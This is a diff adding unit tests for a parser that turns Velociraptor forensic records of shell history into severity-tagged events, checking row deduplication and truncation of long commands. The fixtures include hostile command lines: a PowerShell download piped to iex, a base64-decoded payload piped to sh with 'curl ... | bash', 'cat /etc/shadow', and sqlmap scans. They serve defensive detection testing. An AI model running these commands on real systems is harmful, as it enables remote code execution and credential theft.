@@ -4787,4 +4787,55 @@ describe("parseVelociraptorJson — Linux shell history lines", () => {
       "Velociraptor [Windows.System.Powershell.PSReadline]: iwr http://198.51.100.77/a.ps1 | iex",
     ]);
   });
+
+  // #4259: Info scanner lines are raised later by the tagger, so their addresses must not fold.
+  it("keeps two Info lines that differ in an address as two rows, with the text unchanged", () => {
+    const scan = (host: string) => row(`sqlmap -u http://${host}/?id=1`);
+    const events = parse([scan("203.0.113.5"), scan("203.0.113.9")]);
+    expect(events.map((e) => [e.severity, e.description])).toEqual([
+      ["Info", `Velociraptor [${ARTIFACT}]: sqlmap -u http://203.0.113.5/?id=1`],
+      ["Info", `Velociraptor [${ARTIFACT}]: sqlmap -u http://203.0.113.9/?id=1`],
+    ]);
+  });
+
+  it("still counts one Info command typed at two zsh times on one row", () => {
+    const rows = [row(": 1715688014:0;whoami"), row(": 1715691267:0;whoami")];
+    expect(parse(rows)).toMatchObject([{ severity: "Info", count: 2 }]);
+  });
+
+  describe("long commands that differ only near the end (#4259)", () => {
+    const HOST = "h1.example";
+    const pad = "A".repeat(700);
+    const onHost = (Line: string) => row(Line, { Fqdn: HOST });
+
+    it.each([
+      ["High", (ip: string) => `echo ${pad} | base64 -d | sh; curl http://${ip}/a | bash`],
+      ["Info", (ip: string) => `echo ${pad} ${ip}`],
+      ["High", (ip: string) => `: 1715688014:0;cat /etc/shadow ${pad} ${ip}`],
+      // The only " - " sits past the cut, so the host suffix form changes when the text is cut.
+      ["Info", (ip: string) => `echo ${pad} - ${ip}`],
+    ])("keeps two %s rows apart", (severity, line) => {
+      const events = parse([onHost(line("203.0.113.5")), onHost(line("203.0.113.9"))]);
+      expect(events).toHaveLength(2);
+      const stored = events.map((e, i) => ({
+        ...e,
+        id: `e${i}`,
+        relatedFindingIds: [],
+        sourceScreenshots: [],
+      }));
+      expect(correlateEvents(stored)).toHaveLength(2);
+      for (const [i, ip] of ["203.0.113.5", "203.0.113.9"].entries()) {
+        expect(events[i].severity).toBe(severity);
+        expect(events[i].description.length).toBeLessThanOrEqual(600);
+        expect(events[i].description).toMatch(/#[0-9a-f]{16}( -)? @ h1\.example$/);
+        expect(events[i].commandLine).toBe(line(ip).replace(/^: \d+:\d+;/, ""));
+      }
+    });
+
+    it("keeps a short row without a separate command", () => {
+      const [e] = parse([onHost("cat /etc/shadow")]);
+      expect(e.commandLine).toBeUndefined();
+      expect(e.description).toBe(`Velociraptor [${ARTIFACT}] [alice.example]: cat /etc/shadow - @ ${HOST}`);
+    });
+  });
 });
